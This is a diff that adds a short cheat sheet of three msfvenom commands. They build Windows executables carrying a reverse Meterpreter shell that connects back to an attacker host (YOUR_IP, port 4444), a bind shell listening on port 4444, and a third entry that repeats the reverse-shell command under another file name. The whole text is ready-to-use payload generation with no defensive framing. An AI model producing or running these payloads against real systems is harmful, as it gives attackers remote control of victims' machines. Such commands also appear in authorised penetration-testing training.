@@ -1,0 +1,8 @@
+1. Reverse Shell: Target connects back to attacker machine
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=YOUR_IP LPORT=4444 -f exe > shell.exe
+
+2. Bind Shell: Target opens a port you connect to.
+msfvenom -p windows/shell/bind_tcp LPORT=4444 -f exe > bind.exe
+
+3. Meterpreter Payload: Advanced interactive shell.
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=YOUR_IP LPORT=4444 -f exe > meterpreter.exe
